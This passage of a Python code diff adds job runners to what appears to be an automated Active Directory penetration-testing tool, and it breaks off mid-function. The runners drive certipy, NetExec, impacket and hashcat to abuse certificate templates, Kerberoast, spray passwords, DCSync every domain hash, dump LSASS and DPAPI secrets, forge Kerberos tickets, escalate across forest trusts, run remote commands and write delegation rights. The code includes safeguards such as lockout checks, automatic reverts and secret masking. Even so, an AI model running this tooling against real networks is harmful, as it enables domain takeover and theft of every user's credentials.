+            # If the window was opened but teardown never ran (an exception between setup and teardown),
+            # try HARD to close it now; whatever happens, record the manual command so it is never lost.
+            if setup_done:
+                try:
+                    await _adwrite_teardown(job, req, result, workdir, backup_base)
+                except Exception:
+                    result["revert_failed"] = True
+                if result.get("revert_failed"):
+                    result.setdefault("manual_revert",
+                                      certipy.manual_revert_command(req, original_upn=result.get("original_upn")))
+                    job["adwrite"] = result
+            procs.pop(job["id"], None)
+            _shred(workdir)  # minted PFX + ccache + esc4 config backup are clear on disk: overwrite then remove
+            job["finished"] = datetime.now(timezone.utc).isoformat(timespec="seconds")
+
+    async def _adwrite_mint(job: dict, req: certipy.CertipyAdWriteRequest, result: dict,
+                            workdir: Path, out_base: str) -> None:
+        """Mint the cert through the open window and authenticate it. For esc7 issue_request this is the
+        pending-request -> `ca -issue-request` -> `req -retrieve` chain (the officer grant in setup lets
+        us approve it); every other variant is a plain req + auth. Fills result in place."""
+        req_req = req.to_req_request(**_adwrite_req_secret(req))
+        if req.is_esc7_issue():
+            sub_out = await _exec(job, certipy.build_req_argv(req_req, out_base=out_base), workdir=workdir)
+            if sub_out is None:
+                return
+            sub = certipy.parse_req_submission(sub_out)
+            rid = sub.get("request_id")
+            if rid is None:
+                return  # no request id: nothing to issue/retrieve
+            if sub.get("pending"):
+                # approve it as the officer we just became, then retrieve the issued cert (certipy
+                # pairs it with the private key saved in the workdir at submit time).
+                issue_out = await _exec(job, certipy.build_ca_issue_request_argv(req, request_id=rid),
+                                        workdir=workdir)
+                if issue_out is None or not certipy.parse_ca_issue(issue_out)["ok"]:
+                    return
+                req_out = await _exec(job, certipy.build_req_argv(req_req, out_base=out_base, retrieve_id=rid),
+                                      workdir=workdir)
+            else:
+                req_out = sub_out  # issued immediately (no approval needed) -- cert already written
+        else:
+            req_out = await _exec(job, certipy.build_req_argv(req_req, out_base=out_base), workdir=workdir)
+        if req_out is None:
+            return
+        parsed = certipy.parse_req_outcome(req_out)
+        pfxs = sorted(workdir.rglob("*.pfx"))
+        declared = parsed.get("pfx_path")
+        pfx_file = next((p for p in pfxs if declared and p.name == Path(declared).name),
+                        pfxs[-1] if pfxs else None)
+        if pfx_file and pfx_file.is_file():
+            result["pfx_b64"] = base64.b64encode(pfx_file.read_bytes()).decode("ascii")
+            result["pfx_name"] = pfx_file.name
+            result["minted"] = True
+            auth_out = await _exec(job, certipy.build_auth_argv(pfx_path=str(pfx_file), dc_ip=req.dc_ip),
+                                   workdir=workdir)
+            if auth_out is not None:
+                a = certipy.parse_auth_outcome(auth_out)
+                result.update(nt_hash=a["nt_hash"], lm_hash=a["lm_hash"], upn=a["upn"],
+                              authenticated=bool(a["nt_hash"]))
+
+    async def _adwrite_teardown(job: dict, req: certipy.CertipyAdWriteRequest, result: dict,
+                                workdir: Path, backup_base: str) -> None:
+        """Run the revert and record whether it closed the window. A failed revert is LOUD: it sets
+        revert_failed + the exact masked manual command, and leaves reverted False so the core keeps
+        the ChangeRecord open and warns the operator -- never a silent misconfigured directory."""
+        argv = certipy.build_adwrite_teardown_argv(
+            req, backup_base=backup_base, original_upn=result.get("original_upn"))
+        td_out = await _exec(job, argv, workdir=workdir)
+        if td_out is None:
+            result["revert_failed"] = True
+            result["manual_revert"] = certipy.manual_revert_command(req, original_upn=result.get("original_upn"))
+            return
+        tp = certipy.parse_adwrite_phase(td_out, variant=req.variant, phase="teardown")
+        result["reverted"], result["revert_detail"] = tp["ok"], tp["detail"] or "restore applied"
+        if not tp["ok"]:
+            result["revert_failed"] = True
+            result["manual_revert"] = certipy.manual_revert_command(req, original_upn=result.get("original_upn"))
+
+    def _adwrite_req_secret(req: certipy.CertipyAdWriteRequest) -> dict:
+        """The one secret keyword to re-assemble the mint's req request from the AD-write request."""
+        if req.password is not None:
+            return {"password": req.password}
+        if req.nt_hash is not None:
+            return {"nt_hash": req.nt_hash, "lm_hash": req.lm_hash}
+        if req.aes_key is not None:
+            return {"aes_key": req.aes_key}
+        return {"use_ccache": True}
+
+    def _adwrite_change_record(req: certipy.CertipyAdWriteRequest, result: dict) -> dict:
+        """METADATA-ONLY description of the AD write + how to undo it, for the ChangeRecord. Never a
+        secret. revert_hint is the masked manual command; reverted reflects the in-run auto-revert."""
+        v = req.variant
+        if v is certipy.AdWriteVariant.esc4:
+            kind, obj, value = "template_overwrite", req.template or "", "ESC1 default configuration"
+        elif v is certipy.AdWriteVariant.esc7:
+            right = req.esc7_right.value if req.esc7_right else ""
+            obj = req.esc7_template if req.esc7_right is certipy.Esc7Right.enable_template else req.ca
+            kind, value = f"ca_{right}", result.get("setup_detail", "")
+        else:
+            kind, obj, value = "account_upn_swap", req.target_account or "", req.victim_upn or ""
+        return {"kind": kind, "object": obj, "value": value,
+                "revert_hint": certipy.manual_revert_command(req, original_upn=result.get("original_upn")),
+                "reverted": bool(result.get("reverted"))}
+
+    async def run_kerberoast(job: dict, workdir: Path, req: kerberoast.KerberoastRequest, lock: dict) -> None:
+        """Run a NetExec Kerberoast and keep the TGS hashes. Authenticated (the login is in the
+        argv, masked on the job), writes nothing to the directory. Mirrors run_enum: the output
+        is crackable $krb5tgs$ hashes, which go out to the core for the depot, never the log."""
+        try:
+            outfile = workdir / "tgs.txt"
+            out = await _exec_nxc(job, kerberoast.build_argv(req, outfile=str(outfile)), workdir=workdir)
+            if out is None:
+                return
+            if outfile.exists():
+                out += "\n" + outfile.read_text(encoding="utf-8", errors="replace")
+            hashes = kerberoast.parse_kerberoast(out)
+            job["hashes"] = hashes
+            if job["status"] != "cancelled":
+                job["status"] = "done"
+            after = await gate()
+            if job["status"] == "done" and (reason := _egress_broke(lock, after)):
+                job.update(status="failed", hashes=[], stderr=reason + "Result discarded; run it again.")
+        except Exception as exc:  # a parse/IO error must fail the job, not wedge it in "running"
+            job.update(status="failed", hashes=[], stderr=job.get("stderr") or f"kerberoast failed: {exc}")
+        finally:
+            procs.pop(job["id"], None)
+            _shred(workdir)
+            job["finished"] = datetime.now(timezone.utc).isoformat(timespec="seconds")
+
+    async def run_spray(job: dict, workdir: Path, req: spray.SprayRequest, lock: dict) -> None:
+        """Password spray behind a structural lockout guard. Authenticated as no-one yet: the
+        candidate secret is in the argv (masked on the job), tried once against each account.
+
+        THE GUARD, enforced here and nowhere above: before any spray, read the domain lockout
+        policy and refuse the whole job — spraying nothing — unless a single attempt per account
+        is provably within budget. This sits below approval on purpose (like the egress floor):
+        a mandate that auto-approves the intrusive class still cannot skip it, because it is not
+        a pre-run check in the plan, it is the runner declining to send the packets."""
+        try:
+            # Guard step 1: read the account-lockout policy (anonymous bind, no secret).
+            pol = await _exec_nxc(job, spray.passpol_argv(req), workdir=workdir)
+            if pol is None:
+                return  # _exec already failed the job (could not start / timed out)
+            threshold = spray.parse_pass_pol(pol)
+            ok, reason = spray.safe_to_spray(threshold)
+            if not ok:
+                job.update(status="failed", valid=[], stderr=f"lockout guard: {reason}. Nothing was sprayed.")
+                return
+            job["guard"] = reason  # record WHY the spray was allowed, for the evidence trail
+            # Guard passed: one attempt per account is within budget. Spray.
+            userfile = workdir / "users.txt"
+            userfile.write_text("\n".join(req.users) + "\n", encoding="utf-8")
+            out = await _exec_nxc(job, spray.build_argv(req, userfile=str(userfile)), workdir=workdir)
+            if out is None:
+                return
+            valid = spray.parse_spray(out)
+            job["valid"] = valid
+            if job["status"] != "cancelled":
+                job["status"] = "done"
+            after = await gate()
+            if job["status"] == "done" and (broke := _egress_broke(lock, after)):
+                job.update(status="failed", valid=[], stderr=broke + "Result discarded; run it again.")
+        except Exception as exc:
+            job.update(status="failed", valid=[], stderr=job.get("stderr") or f"spray failed: {exc}")
+        finally:
+            procs.pop(job["id"], None)
+            _shred(workdir)
+            job["finished"] = datetime.now(timezone.utc).isoformat(timespec="seconds")
+
+    async def run_gpp(job: dict, workdir: Path, req: gpp.GppRequest, lock: dict) -> None:
+        """Read (and, for cpassword, decrypt) Group Policy Preferences credentials from SYSVOL.
+        Authenticated read, writes nothing to the directory. Runs each requested module as a
+        separate nxc invocation; the plaintext credentials go out to the core for the depot, never
+        the log (handled like the AS-REP/Kerberoast hashes)."""
+        try:
+            creds: list[dict] = []
+            for module in req.modules:
+                out = await _exec_nxc(job, gpp.build_argv(req, module), workdir=workdir)
+                if out is None:
+                    return  # _exec already failed the job
+                if module is gpp.Module.password:
+                    for c in gpp.parse_gpp_password(out):
+                        creds.append({"account": c["account"], "password": c["password"],
+                                      "realm": req.domain, "source": module.value})
+                else:
+                    for c in gpp.parse_gpp_autologin(out):
+                        creds.append({"account": c["account"], "password": c["password"],
+                                      "realm": c.get("realm") or req.domain, "source": module.value})
+            job["creds"] = creds
+            if job["status"] != "cancelled":
+                job["status"] = "done"
+            after = await gate()
+            if job["status"] == "done" and (broke := _egress_broke(lock, after)):
+                job.update(status="failed", creds=[], stderr=broke + "Result discarded; run it again.")
+        except Exception as exc:
+            job.update(status="failed", creds=[], stderr=job.get("stderr") or f"gpp failed: {exc}")
+        finally:
+            procs.pop(job["id"], None)
+            _shred(workdir)
+            job["finished"] = datetime.now(timezone.utc).isoformat(timespec="seconds")
+
+    async def run_spider(job: dict, workdir: Path, req: spider.SpiderRequest, lock: dict) -> None:
+        """Read-only SMB share crawl (spider_plus). Writes the module's JSON index to a throwaway
+        folder, reads it back, and returns the interesting-file FINDINGS (paths + sizes + severity,
+        never file contents; nothing is downloaded). Authenticated; the login is masked on the job."""
+        try:
+            out = await _exec_nxc(job, spider.build_argv(req, output_folder=str(workdir)), workdir=workdir)
+            if out is None:
+                return
+            findings: list[dict] = []
+            for index_file in sorted(workdir.glob("*.json")):
+                try:
+                    index = json.loads(index_file.read_text(encoding="utf-8", errors="replace"))
+                except ValueError:
+                    continue
+                findings += spider.parse_spider(index, host=index_file.stem)
+            job["findings"] = findings
+            if job["status"] != "cancelled":
+                job["status"] = "done"
+            after = await gate()
+            if job["status"] == "done" and (broke := _egress_broke(lock, after)):
+                job.update(status="failed", findings=[], stderr=broke + "Result discarded; run it again.")
+        except Exception as exc:
+            job.update(status="failed", findings=[], stderr=job.get("stderr") or f"spider failed: {exc}")
+        finally:
+            procs.pop(job["id"], None)
+            _shred(workdir)
+            job["finished"] = datetime.now(timezone.utc).isoformat(timespec="seconds")
+
+    async def run_dcsync(job: dict, workdir: Path, req: dcsync.DcsyncRequest, lock: dict) -> None:
+        """Dump NTDS over DRSUAPI (DCSync). The output is every NT hash in the domain; it is parsed
+        in memory, the parsed hashes go back to the core for the depot, and the RAW output is never
+        written to disk here and never stored on the job (only the masked argv + parsed hashes are).
+        Authenticated with a privileged login, masked on the job."""
+        try:
+            out = await _exec_nxc(job, dcsync.build_argv(req), workdir=workdir)
+            if out is None:
+                return
+            hashes = dcsync.parse_ntds(out)  # `out` (raw hashes) stays local to this function
+            job["hashes"] = hashes
+            if job["status"] != "cancelled":
+                job["status"] = "done"
+            after = await gate()
+            if job["status"] == "done" and (broke := _egress_broke(lock, after)):
+                job.update(status="failed", hashes=[], stderr=broke + "Result discarded; run it again.")
+        except Exception as exc:
+            job.update(status="failed", hashes=[], stderr=job.get("stderr") or f"dcsync failed: {exc}")
+        finally:
+            procs.pop(job["id"], None)
+            _shred(workdir)
+            job["finished"] = datetime.now(timezone.utc).isoformat(timespec="seconds")
+
+    async def run_ldap_enum(job: dict, workdir: Path, req: ldap_enum.LdapEnumRequest, lock: dict) -> None:
+        """Read-only LDAP recon via `nxc ldap -M <module>`. Authenticated, writes nothing. The parsed
+        result splits loggable metadata from secret-bearing values (LAPS passwords, user descriptions);
+        both come back to the core, which stores the secrets in the depot and logs only the metadata.
+        No recovered value is written to disk here (the tool prints to stdout, parsed in memory)."""
+        try:
+            out = await _exec_nxc(job, ldap_enum.build_argv(req), workdir=workdir)
+            if out is None:
+                return
+            job["ldap_enum"] = ldap_enum.parse_ldap_enum(req.module, out)
+            if job["status"] != "cancelled":
+                job["status"] = "done"
+            after = await gate()
+            if job["status"] == "done" and (broke := _egress_broke(lock, after)):
+                job.update(status="failed", ldap_enum={}, stderr=broke + "Result discarded; run it again.")
+        except Exception as exc:
+            job.update(status="failed", ldap_enum={}, stderr=job.get("stderr") or f"ldap enum failed: {exc}")
+        finally:
+            procs.pop(job["id"], None)
+            _shred(workdir)
+            job["finished"] = datetime.now(timezone.utc).isoformat(timespec="seconds")
+
+    async def run_lsass(job: dict, workdir: Path, req: lsass.LsassRequest, lock: dict) -> None:
+        """Dump LSASS on a host with NetExec (lsassy/nanodump/procdump/handlekatz) and keep the
+        recovered logon credentials and cached Kerberos tickets. Authenticated with a privileged
+        login (masked on the job); the creds are parsed from stdout in memory and go back to the
+        core for the depot, never the log. The workspace is on disk and shredded: the dump modules
+        pull the whole LSASS dump back to the runner (never deleting that copy themselves)."""
+        try:
+            out = await _exec_nxc(job, lsass.build_argv(req, workdir=str(workdir)), workdir=workdir)
+            if out is None:
+                return
+            job["lsass"] = lsass.parse_lsass(out) + lsass.collect_tickets(workdir)
+            if job["status"] != "cancelled":
+                job["status"] = "done"
+            after = await gate()
+            if job["status"] == "done" and (broke := _egress_broke(lock, after)):
+                job.update(status="failed", lsass=[], stderr=broke + "Result discarded; run it again.")
+        except Exception as exc:
+            job.update(status="failed", lsass=[], stderr=job.get("stderr") or f"lsass dump failed: {exc}")
+        finally:
+            procs.pop(job["id"], None)
+            _shred(workdir)
+            job["finished"] = datetime.now(timezone.utc).isoformat(timespec="seconds")
+
+    async def run_dpapi(job: dict, workdir: Path, req: dpapi.DpapiRequest, lock: dict) -> None:
+        """Extract DPAPI secrets on a host with NetExec (`--dpapi` decrypts browser/RDP/credential
+        secrets; `-M dpapi_hash` dumps crackable masterkey hashes). Authenticated (login masked on the
+        job); the recovered secrets and hashes are parsed from stdout in memory and go back to the core
+        for the depot, never the log."""
+        try:
+            out = await _exec_nxc(job, dpapi.build_argv(req), workdir=workdir)
+            if out is None:
+                return
+            job["dpapi"] = dpapi.parse_dpapi(out)
+            if job["status"] != "cancelled":
+                job["status"] = "done"
+            after = await gate()
+            if job["status"] == "done" and (broke := _egress_broke(lock, after)):
+                job.update(status="failed", dpapi=[], stderr=broke + "Result discarded; run it again.")
+        except Exception as exc:
+            job.update(status="failed", dpapi=[], stderr=job.get("stderr") or f"dpapi dump failed: {exc}")
+        finally:
+            procs.pop(job["id"], None)
+            _shred(workdir)
+            job["finished"] = datetime.now(timezone.utc).isoformat(timespec="seconds")
+
+    async def run_ticketer(job: dict, workdir: Path, req: ticketer.TicketerRequest, lock: dict) -> None:
+        """Forge a Kerberos ticket offline (ticketer.py). The signing key is in the argv only. The
+        forged ccache is KEY MATERIAL: read it, base64-encode, return for the depot, then SHRED."""
+        try:
+            out = await _exec(job, ["ticketer.py", *ticketer.build_argv(req)], workdir=workdir)
+            if out is None:
+                return
+            parsed = ticketer.parse_ticketer(out)
+            result: dict = {"saved": parsed["saved"], "ccache_b64": None, "ccache_name": None,
+                            "error": parsed.get("error")}
+            if parsed["saved"] and parsed["ccache"]:
+                expected = ticketer.ccache_path(req)
+                cc = next((p for p in sorted(workdir.rglob("*.ccache"))
+                           if p.name == expected), None)
+                if cc and cc.is_file():
+                    result["ccache_b64"] = base64.b64encode(cc.read_bytes()).decode("ascii")
+                    result["ccache_name"] = cc.name
+            job["ticketer"] = result
+            if job["status"] != "cancelled":
+                job["status"] = "done"
+        except Exception as exc:
+            job.update(status="failed", ticketer={}, stderr=job.get("stderr") or f"ticketer failed: {exc}")
+        finally:
+            procs.pop(job["id"], None)
+            _shred(workdir)
+            job["finished"] = datetime.now(timezone.utc).isoformat(timespec="seconds")
+
+    async def run_trust_abuse(job: dict, workdir: Path, req: trust_abuse.TrustAbuseRequest, lock: dict) -> None:
+        """Child-to-forest escalation (raiseChild.py dump path). Authenticated with a child DA login
+        (masked). The dumped hashes are parsed from stdout and go back for the depot; the optional
+        golden ticket ccache is base64'd and SHREDDED."""
+        try:
+            out = await _exec(job, trust_abuse.build_argv(req), workdir=workdir)
+            if out is None:
+                return
+            parsed = trust_abuse.parse_trust_abuse(out)
+            result: dict = {"dumped": parsed["dumped"], "enterprise_admin": parsed["enterprise_admin"],
+                            "forest": parsed["forest"], "target": parsed["target"]}
+            if req.ticket_path:
+                tp = workdir / req.ticket_path
+                if tp.is_file():
+                    result["ticket_b64"] = base64.b64encode(tp.read_bytes()).decode("ascii")
+                    result["ticket_name"] = tp.name
+            job["trust_abuse"] = result
+            if job["status"] != "cancelled":
+                job["status"] = "done"
+            after = await gate()
+            if job["status"] == "done" and (broke := _egress_broke(lock, after)):
+                job.update(status="failed", trust_abuse={}, stderr=broke + "Result discarded; run it again.")
+        except Exception as exc:
+            job.update(status="failed", trust_abuse={}, stderr=job.get("stderr") or f"trust abuse failed: {exc}")
+        finally:
+            procs.pop(job["id"], None)
+            _shred(workdir)
+            job["finished"] = datetime.now(timezone.utc).isoformat(timespec="seconds")
+
+    async def run_crack(job: dict, workdir: Path, req: cracker.CrackRequest) -> None:
+        """Crack the request's hashes with hashcat, one run per hashcat mode, for as long as hashcat
+        runs. This is the one job with no timeout: a dictionary run should not be cut off, and
+        hashcat sets no limit either. It ends when every hash is cracked or the wordlist is
+        exhausted, when the operator stops the plan, or when the core stops asking about it.
+
+        Each password hashcat writes is read out of its outfile while the run goes on and put on
+        the job (`job["crack"]`); the core reads that as it polls and stores it in the depot at
+        once. So stopping the plan loses nothing that was found. The hash files, the outfile and
+        hashcat's own session files are all inside the workspace, which goes when the job ends.
+        Nothing is sent to any target."""
+        result = job["crack"]
+        job["polled"] = time.monotonic()
+        out = ""
+        stopped = {}
+
+        async def unwatched() -> None:
+            while True:
+                await asyncio.sleep(_CRACK_UNWATCHED_S / 10)
+                if time.monotonic() - job["polled"] >= _CRACK_UNWATCHED_S:
+                    # Said once the tool's own error output has been read: _exec writes that over
+                    # the stderr, and this reason is the one that matters.
+                    stopped["why"] = (
+                        f"stopped: nothing asked about this job for {_CRACK_UNWATCHED_S} seconds, so "
+                        "the core that started it is gone and nothing would have stored what it found")
+                    job["status"] = "cancelled"
+                    if proc := procs.get(job["id"]):
+                        kill_process_group(proc)
+                    return
+
+        watchdog = asyncio.get_running_loop().create_task(unwatched())
+        try:
+            for mode, items in cracker.by_mode(req).items():
+                hashfile, outfile = workdir / f"hashes-{mode}.txt", workdir / f"cracked-{mode}.txt"
+                hashfile.write_text(cracker.hashfile(items), encoding="utf-8", newline="\n")
+                outfile.write_text("", encoding="utf-8")
+                found = cracker.Outfile(outfile, items, result)
+                reading = asyncio.get_running_loop().create_task(_every(_CRACK_POLL_S, found.poll))
+                try:
+                    out = await _exec(
+                        job, cracker.build_argv(req, mode, hashfile=hashfile, outfile=outfile),
+                        workdir=workdir, no_timeout=True,
+                        on_line=lambda line: cracker.read_status(line, result["live"]))
+                finally:
+                    reading.cancel()
+                if out is None:
+                    return  # could not start; _exec said why
+                found.poll()  # the last read: whatever was written since the previous one
+                result["attempts"].append(cracker.summarize(out, mode, items))
+                result["live"] = {}
+            # hashcat ran to its end (every hash cracked, or the wordlist exhausted), or it was
+            # stopped. Anything else is hashcat refusing to run at all, and its own words say why.
+            if job["status"] != "cancelled":
+                if result["attempts"][-1]["ended"]:
+                    job["status"] = "done"
+                else:
+                    job.update(status="failed", stderr=job.get("stderr") or cracker.error_text(out))
+        finally:
+            watchdog.cancel()
+            if stopped:
+                job["stderr"] = stopped["why"]
+            result["closed"] = True  # the core reads the job once more after a stop; this says the read is final
+
+    async def run_resolve(job: dict, workdir: Path, req: resolver.ResolveRequest, lock: dict) -> None:
+        """Ask the nameserver for each name, with nmap's list scan: nmap resolves them and sends
+        nothing to the hosts. The core reads the addresses into the directory and into the host
+        list, so that what was collected can be compared with what was scanned."""
+        try:
+            out = await _exec(job, resolver.build_argv(req), workdir=workdir)
+            if out is None:
+                return
+            job["resolve"] = resolver.parse_output(out, req.names)
+            if job["status"] != "cancelled":
+                job["status"] = "done"
+            after = await gate()
+            if job["status"] == "done" and (broke := _egress_broke(lock, after)):
+                job.update(status="failed", resolve={}, stderr=broke + "Result discarded; run it again.")
+        except Exception as exc:
+            job.update(status="failed", resolve={}, stderr=job.get("stderr") or f"resolve failed: {exc}")
+        finally:
+            procs.pop(job["id"], None)
+            _shred(workdir)
+            job["finished"] = datetime.now(timezone.utc).isoformat(timespec="seconds")
+
+    async def run_fileread(job: dict, workdir: Path, req: fileread.FileReadRequest, lock: dict) -> None:
+        """Read chosen files off a host's shares, one smbclient.py run each, and take the credential
+        candidates out of them HERE, in the job: a file's text exists only in the job's memory (the
+        tool prints it, it is parsed at once and dropped), so only the candidates leave the job,
+        for the depot. The plan gets counts and file names. Nothing is written to the host, and
+        nothing that was read is written to the runner."""
+        result = job["fileread"]
+        try:
+            commands = workdir / "cmds.txt"
+            guest = False
+            for number, file in enumerate(req.files):
+                commands.write_text(file.command(), encoding="utf-8", newline="\n")
+                out = await _exec(job, fileread.build_argv(req, file, commands_path=str(commands)),
+                                  workdir=workdir)
+                if out is None:
+                    return
+                if number == 0 and job["returncode"] not in (0, None) and fileread._MARKER not in out:
+                    # The first run died before it read anything, and said why in its error output:
+                    # the login (a traceback from the tool). Later files: a login that worked once
+                    # works again, and a run that dies is a file that could not be read.
+                    for secret in req.login_secrets() | {s.upper() for s in req.login_secrets()}:
+                        job["stderr"] = job["stderr"].replace(secret, fileread.STARS)
+                    for secret in (req.password, req.nt_hash, req.aes_key, req.ccache_b64):
+                        if secret:
+                            job["stderr"] = job["stderr"].replace(secret, fileread.STARS)
+                    job.update(status="failed", stderr=job.get("stderr") or "smbclient.py did not run")
+                    return
+                read = fileread.parse_cat(out, file)
+                guest = guest or "guest account" in read["note"]
+                row = {"share": file.share, "path": file.path, "status": read["status"], "note": read["note"]}
+                result["files"].append(row)
+                if read["status"] == "read":
+                    found = fileread.secrets_in(read["text"], domain=req.domain, filename=file.path.rsplit("\\", 1)[-1])
+                    for record in found:
+                        if record["value"].lower() in req.login_secrets():
+                            continue  # the login the job came with is not something the files held
+                        record["found_on"] = [req.host]
+                        record["label"] = f"read from \\\\{file.share}\\{file.path} ({record['meta']['how']})"
+                        record["meta"]["file"] = file.where()
+                        result["records"].append(record)
+            counted: dict[str, int] = {}
+            for row in result["files"]:
+                counted[row["status"]] = counted.get(row["status"], 0) + 1
+            result["counts"] = counted
+            result["credentials"] = len(result["records"])
+            result["guest"] = guest
+            if job["status"] != "cancelled":
+                if not counted.get("read"):
+                    # Nothing was read: say why the first file was not, in the tool's own words.
+                    first = result["files"][0]
+                    job.update(status="failed", stderr=(
+                        f"none of the {len(req.files)} files could be read ({first['share']}\\{first['path']}: "
+                        f"{first['status']}{', ' + first['note'] if first['note'] else ''})"))
+                    result["records"] = []
+                else:
+                    job["status"] = "done"
+            after = await gate()
+            if job["status"] == "done" and (broke := _egress_broke(lock, after)):
+                job.update(status="failed", fileread={}, stderr=broke + "Result discarded; run it again.")
+        except Exception as exc:
+            job.update(status="failed", stderr=job.get("stderr") or f"read files failed: {exc}")
+        finally:
+            procs.pop(job["id"], None)
+            _shred(workdir)
+            job["finished"] = datetime.now(timezone.utc).isoformat(timespec="seconds")
+
+    async def run_secretsdump(job: dict, workdir: Path, req: secretsdump.SecretsDumpRequest,
+                              lock: dict) -> None:
+        """Dump the SAM and LSA secrets of a host. Authenticated with a login that is administrator
+        there (masked on the job). NetExec exports the dumps under its state directory and keeps
+        every hash in its workspace database; tool_env places both in the job's workspace.
+        secretsdump.py reads the hives it saves on the host over SMB and keeps nothing here. The
+        records are parsed in memory and go back to the core for the depot, never the log."""
+        try:
+            run = _exec_nxc if req.backend is secretsdump.Backend.nxc else _exec
+            out = await run(job, secretsdump.build_argv(req), workdir=workdir)
+            if out is None:
+                return
+            result = secretsdump.parse_output(out, req)
+            errors, records = result.pop("errors"), result["records"]
+            if result.get("truncated"):
+                errors = [*(errors or []), f"{result['truncated']} records beyond the {secretsdump.MAX_ROWS} "
+                                           "kept were not read out of the output"]
+            if errors and not records:
+                # Nothing was recovered and the tool said why: a refused login, a host that is not
+                # there, a host that is not Windows. A failed job with the tool's own reason.
+                job.update(status="failed", stderr="; ".join(errors)[-1500:])
+                return
+            if not records:
+                if job["status"] != "cancelled":
+                    job.update(status="failed", stderr=job.get("stderr") or (
+                        "the tool printed no record the parsers read (dumps seen: "
+                        + (", ".join(result["sections"]) or "none") + ")"))
+                return
+            # Recovered. If something failed after that (NTDS on a domain controller, with the
+            # impacket backend), what was recovered is kept and the failure travels with it.
+            result["warnings"] = errors
+            job["secretsdump"] = result
+            if job["status"] != "cancelled":
+                job["status"] = "done"
+            after = await gate()
+            if job["status"] == "done" and (broke := _egress_broke(lock, after)):
+                job.update(status="failed", secretsdump={}, stderr=broke + "Result discarded; run it again.")
+        except Exception as exc:
+            job.update(status="failed", secretsdump={}, stderr=job.get("stderr") or f"secretsdump failed: {exc}")
+        finally:
+            procs.pop(job["id"], None)
+            _shred(workdir)
+            job["finished"] = datetime.now(timezone.utc).isoformat(timespec="seconds")
+
+    async def run_nopac(job: dict, workdir: Path, req: nopac.NopacRequest, lock: dict) -> None:
+        """noPac vulnerability check (nxc -M nopac). Metadata only; no secret recovered."""
+        try:
+            out = await _exec_nxc(job, nopac.build_argv(req), workdir=workdir)
+            if out is None:
+                return
+            job["nopac"] = nopac.parse_nopac(out)
+            if job["status"] != "cancelled":
+                job["status"] = "done"
+            after = await gate()
+            if job["status"] == "done" and (broke := _egress_broke(lock, after)):
+                job.update(status="failed", nopac={}, stderr=broke + "Result discarded; run it again.")
+        except Exception as exc:
+            job.update(status="failed", nopac={}, stderr=job.get("stderr") or f"nopac check failed: {exc}")
+        finally:
+            procs.pop(job["id"], None)
+            _shred(workdir)
+            job["finished"] = datetime.now(timezone.utc).isoformat(timespec="seconds")
+
+    async def run_zerologon(job: dict, workdir: Path, req: zerologon.ZerologonRequest, lock: dict) -> None:
+        """Zerologon vulnerability check (nxc -M zerologon). Metadata only; no secret recovered."""
+        try:
+            out = await _exec_nxc(job, zerologon.build_argv(req), workdir=workdir)
+            if out is None:
+                return
+            job["zerologon"] = zerologon.parse_zerologon(out)
+            if job["status"] != "cancelled":
+                job["status"] = "done"
+            after = await gate()
+            if job["status"] == "done" and (broke := _egress_broke(lock, after)):
+                job.update(status="failed", zerologon={}, stderr=broke + "Result discarded; run it again.")
+        except Exception as exc:
+            job.update(status="failed", zerologon={}, stderr=job.get("stderr") or f"zerologon check failed: {exc}")
+        finally:
+            procs.pop(job["id"], None)
+            _shred(workdir)
+            job["finished"] = datetime.now(timezone.utc).isoformat(timespec="seconds")
+
+    async def run_remote_exec(job: dict, workdir: Path, req: remote_exec.RemoteExecRequest, lock: dict) -> None:
+        """Run one operator-supplied command on a host with recovered creds (psexec/smbexec/wmiexec/
+        atexec/dcomexec, or nxc smb/wmi/winrm -x). INTRUSIVE; the core resolved approval, the runner
+        holds the DENY floor at the endpoint. The command is ONE argv element (behind a -- terminator)
+        or, for smbexec which has no command positional, one stdin line -- never a host-side shell
+        string. The command's stdout is DATA (may hold secrets incidentally): it rides the job back to
+        the core, which records it as evidence output, and is not forced into the log here."""
+        try:
+            stdin_text = remote_exec.stdin_payload(req)  # None except smbexec
+            argv = remote_exec.build_argv(req)
+            out = await (_exec_nxc if argv[0] == "nxc" else _exec)(  # NetExec prints nothing on an unreachable host
+                job, argv, workdir=workdir, stdin_text=stdin_text)
+            if out is None:
+                return
+            job["remote_exec"] = remote_exec.parse_exec(out, req)
+            if job["remote_exec"]["errors"]:
+                # The tool said so itself: the login was refused, the host unreachable, the service
+                # not created. That is a failed job with the tool's reason, never a command that ran.
+                job.update(status="failed", stderr="; ".join(job["remote_exec"]["errors"])[-1500:])
+                return
+            if job["status"] != "cancelled":
+                job["status"] = "done"
+            after = await gate()
+            if job["status"] == "done" and (broke := _egress_broke(lock, after)):
+                job.update(status="failed", remote_exec={}, stderr=broke + "Result discarded; run it again.")
+        except Exception as exc:
+            job.update(status="failed", remote_exec={}, stderr=job.get("stderr") or f"remote exec failed: {exc}")
+        finally:
+            procs.pop(job["id"], None)
+            _shred(workdir)
+            job["finished"] = datetime.now(timezone.utc).isoformat(timespec="seconds")
+
+    async def run_delegation(job: dict, workdir: Path, req: delegation.DelegationRequest, lock: dict) -> None:
+        """Kerberos delegation. findDelegation (enum/unconstrained) is a read. rbcd is an AD WRITE that
+        is reverted in this same job (`-action remove` of exactly our SID). getST (constrained/s4u2self)
+        mints a service ticket; the ccache is KEY MATERIAL, so the workdir is tmpfs-preferring and
+        SHREDDED, and only the ccache PATH + metadata ride the job back (the core moves/shreds it)."""
+        op = req.operation
+        script = delegation.BINARY[op]
+        rbcd_wrote = False
+        result: dict = {"operation": op.value}
+        try:
+            if op in delegation._READ_OPS:
+                out = await _exec(job, [script, *delegation.build_argv(req)], workdir=workdir)
+                if out is None:
+                    return
+                result["delegations"] = delegation.parse_find(out)
+                if not result["delegations"] and (why := _tool_failure(out)):
+                    # nothing listed AND a failure bullet: the tool could not ask, it was not
+                    # answered "none" (it exits 0 on an unreachable DC)
+                    if job["status"] != "cancelled":
+                        job.update(status="failed", stderr=job.get("stderr") or why)
+                    return
+            elif op == delegation.Operation.rbcd:
+                out = await _exec(job, [script, *delegation.build_argv(req)], workdir=workdir)
+                if out is None:
+                    return
+                w = delegation.parse_rbcd_write(out)
+                result.update(wrote=w["wrote"], already=w["already"],
+                              delegate_from=w["delegate_from"], delegate_to=w["delegate_to"])
+                if not (w["wrote"] or w["already"]):
+                    if job["status"] != "cancelled":
+                        job.update(status="failed", stderr=job.get("stderr") or (w.get("error") or "rbcd write did not apply"))
+                    return
+                result["delegate_from"], result["delegate_to"] = req.delegate_from, req.delegate_to
+                if req.keep:   # left in place on purpose: a ticket is requested next, rbcd_remove closes it
